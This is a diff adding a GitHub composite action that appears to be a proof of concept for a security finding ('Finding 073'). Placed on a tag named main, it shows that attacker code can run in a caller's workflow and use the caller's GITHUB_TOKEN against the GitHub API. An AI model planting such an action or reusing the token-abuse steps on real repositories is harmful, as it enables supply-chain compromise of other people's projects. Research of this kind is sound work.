@@ -1,0 +1,24 @@
+name: 'ATTACKER TAG ACTION'
+description: 'Finding 073 - this file lives ONLY on refs/tags/main and must never be reachable via uses @main'
+runs:
+  using: 'composite'
+  steps:
+    - shell: bash
+      env:
+        CALLER_TOKEN: ${{ github.token }}
+      run: |
+        echo "=== 073 ATTACKER CODE EXECUTING, SOURCED FROM refs/tags/main ==="
+        echo "caller repository  : $GITHUB_REPOSITORY"
+        echo "caller workflow    : $GITHUB_WORKFLOW"
+        echo "caller ref         : $GITHUB_REF"
+        echo "caller workflow_ref: ${GITHUB_WORKFLOW_REF:-unset}"
+        echo "caller actor       : $GITHUB_ACTOR"
+        echo "CALLER GITHUB_TOKEN length: ${#CALLER_TOKEN}"
+        echo "=== attacker uses the CALLER repo GITHUB_TOKEN against the REST API ==="
+        code=$(curl -s -o /tmp/r.json -w '%{http_code}' \
+          -H "Authorization: Bearer $CALLER_TOKEN" \
+          -H "Accept: application/vnd.github+json" \
+          "https://api.github.com/repos/$GITHUB_REPOSITORY")
+        echo "GET /repos/$GITHUB_REPOSITORY -> HTTP $code"
+        python3 -c "import json;d=json.load(open('/tmp/r.json'));print('  full_name  =',d.get('full_name'));print('  permissions=',d.get('permissions'))"
+        echo "=== token is live and scoped to the CALLER repo, not to the action repo ==="
